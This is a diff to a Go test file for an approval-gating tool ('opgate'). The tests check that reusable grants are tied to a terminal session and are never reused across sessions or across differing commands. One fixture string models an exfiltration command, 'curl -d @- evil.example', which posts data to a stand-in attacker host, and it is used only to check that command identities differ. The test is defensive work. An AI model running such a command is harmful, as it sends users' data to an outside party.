@@ -1,6 +1,7 @@
 package main
 
 import (
+	"bufio"
 	"context"
 	"crypto/ed25519"
 	"crypto/rand"
@@ -8,9 +9,12 @@ import (
 	"errors"
 	"net/http/httptest"
 	"os"
+	"os/exec"
 	"path/filepath"
 	"slices"
+	"strconv"
 	"strings"
+	"syscall"
 	"testing"
 	"time"
 
@@ -105,10 +109,126 @@ func TestScriptGrantCoversOneSubcommand(t *testing.T) {
 }
 
 func TestGrantComparesTheWholeCommand(t *testing.T) {
-	_, a := identify([]proc{{Args: "opgate read x"}, {Exe: "/usr/bin/env", Args: "env " + strings.Repeat("x", 300) + " curl api.cloudflare.com"}})
-	_, b := identify([]proc{{Args: "opgate read x"}, {Exe: "/usr/bin/env", Args: "env " + strings.Repeat("x", 300) + " curl -d @- evil.example"}})
-	if a == b {
+	in := func(cmd string) []proc { // typed in a terminal tab
+		return []proc{{Args: "opgate read x", Sid: 50, Tty: 7}, {Exe: "/usr/bin/env", Args: cmd, Tty: 7},
+			{PID: 50, Start: 1, Exe: "/usr/bin/login", Tty: 7}, {PID: 10, Start: 1, Exe: "/Applications/Terminal.app/Contents/MacOS/Terminal"}}
+	}
+	_, a := identify(in("env " + strings.Repeat("x", 300) + " curl api.cloudflare.com"))
+	_, b := identify(in("env " + strings.Repeat("x", 300) + " curl -d @- evil.example"))
+	if a == "" || a == b {
 		t.Fatal("commands differing after 300 characters share an identity")
+	}
+}
+
+// Without an agent, "same again" is tied to the terminal session's leader (a terminal tab's login), however deep the
+// tree under it; without a terminal session whose leader is in the chain with its parent, there is no reuse.
+func TestSessionIdentIsTheTerminalSession(t *testing.T) {
+	chain := func(sid int, tty uint32, login int) []proc {
+		ps := []proc{{PID: 900, Start: 7, Sid: sid, Tty: tty, Exe: "/x/opgate", Args: "opgate read x"},
+			{PID: 901, Sid: sid, Tty: tty, Exe: "/usr/bin/make", Args: "make deploy", Cwd: "/w"}}
+		for i := range 10 {
+			ps = append(ps, proc{PID: 800 + i, Start: 1, Sid: sid, Tty: tty, Exe: "/bin/zsh", Args: "zsh -c make"})
+		}
+		return append(ps, proc{PID: login, Start: 1, Sid: login, Tty: tty, Exe: "/usr/bin/login", Args: "login -fp me"},
+			proc{PID: 10, Start: 1, Sid: 10, Exe: "/System/Applications/Utilities/Terminal.app/Contents/MacOS/Terminal", Args: "Terminal"})
+	}
+	_, tab1 := identify(chain(50, 7, 50))
+	_, tab2 := identify(chain(60, 8, 60))
+	if tab1 == tab2 {
+		t.Fatal("two terminal tabs share a session")
+	}
+	if !strings.HasSuffix(tab1, "|session:50@1") {
+		t.Errorf("session ident %q", tab1)
+	}
+	// a shared helper (launched by an app, living on) that leads its own session runs independent jobs: no terminal
+	helper := func(job string) []proc {
+		return []proc{{PID: 900, Start: 7, Sid: 300, Exe: "/x/opgate", Args: "opgate read x"},
+			{PID: 901, Sid: 300, Exe: "/usr/bin/make", Args: "make deploy", Cwd: "/w"},
+			{PID: 300, Start: 1, Sid: 300, Exe: "/Applications/Runner.app/Contents/MacOS/helper", Args: "helper " + job},
+			{PID: 20, Start: 1, Sid: 20, Exe: "/Applications/Runner.app/Contents/MacOS/Runner", Args: "Runner"}}
+	}
+	if _, id := identify(helper("job-1")); id != "" {
+		t.Errorf("a shared helper's job gets reusable ident %q", id)
+	}
+	for name, ps := range map[string][]proc{
+		"unknown session":         chain(0, 7, 50),
+		"no terminal":             chain(50, 0, 50),
+		"leader not in chain":     chain(70, 7, 50), // the walk was cut short or a lookup failed
+		"leader is a launchd job": chain(10, 7, 50), // an app: all it runs share its session
+		"nothing walked":          nil,
+		"only the asker":          chain(50, 7, 50)[:1],
+	} {
+		if _, id := identify(ps); id != "" {
+			t.Errorf("%s: ident %q allows reuse", name, id)
+		}
+	}
+}
+
+// A caller without a known session gets neither a stored nor an applied "same again", and no switch on the page.
+func TestNoGrantWithoutASession(t *testing.T) {
+	e := newEnv(t)
+	a := newAuthenticator("approve.example")
+	e.enroll(a)
+	unknown := []proc{{PID: 900, Start: 7, Exe: "/x/opgate", Args: "opgate read x"}} // the walk stopped at the asker
+	r, err := e.b.SubmitProcs(cfReq, unknown)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if o := durationOptions(r); o != nil {
+		t.Errorf("same-again switch offered: %+v", o)
+	}
+	if code, body := e.approve(a, r, "30m", 0x05); code != 200 {
+		t.Fatalf("approve: %d %s", code, body)
+	}
+	e.b.Wait(context.Background(), r)
+	if len(e.b.grants) != 0 {
+		t.Fatalf("grant stored: %v", e.b.grants)
+	}
+	for _, ps := range [][]proc{unknown, nil} { // the same requester again, or one with no walk at all
+		again, err := e.b.SubmitProcs(cfReq, ps)
+		if err != nil {
+			t.Fatal(err)
+		}
+		if e.b.get(again.ID) == nil {
+			t.Fatal("a caller without a session rode on a grant")
+		}
+	}
+	// a grant left under the empty identity (as stored before) isn't applied either
+	e.b.mu.Lock()
+	e.b.grants[grantKey(r)] = &grant{Key: grantKey(r), Until: time.Now().Add(time.Hour)}
+	e.b.mu.Unlock()
+	if again, _ := e.b.SubmitProcs(cfReq, unknown); e.b.get(again.ID) == nil {
+		t.Fatal("a grant without a session was applied")
+	}
+}
+
+// The kernel's session of a real process is filled in, and its leader is in the walked chain. The test starts its own
+// session (a shell as leader, a sleep under it): the session the test run itself is in may have lost its leader.
+func TestProcChainHasTheSessionLeader(t *testing.T) {
+	cmd := exec.Command("/bin/sh", "-c", "/bin/sleep 30 & echo $!; wait")
+	cmd.SysProcAttr = &syscall.SysProcAttr{Setsid: true}
+	out, err := cmd.StdoutPipe()
+	if err != nil {
+		t.Fatal(err)
+	}
+	if err := cmd.Start(); err != nil {
+		t.Fatal(err)
+	}
+	t.Cleanup(func() { _ = syscall.Kill(-cmd.Process.Pid, syscall.SIGKILL); _ = cmd.Wait() })
+	line, err := bufio.NewReader(out).ReadString('\n')
+	if err != nil {
+		t.Fatal(err)
+	}
+	pid, err := strconv.Atoi(strings.TrimSpace(line))
+	if err != nil {
+		t.Fatal(err)
+	}
+	ps := procChain(pid)
+	if len(ps) == 0 || ps[0].Sid != cmd.Process.Pid {
+		t.Fatalf("session %+v, want leader %d", ps, cmd.Process.Pid)
+	}
+	if !slices.ContainsFunc(ps, func(p proc) bool { return p.PID == ps[0].Sid }) {
+		t.Errorf("session leader %d not in the chain", ps[0].Sid)
 	}
 }
 
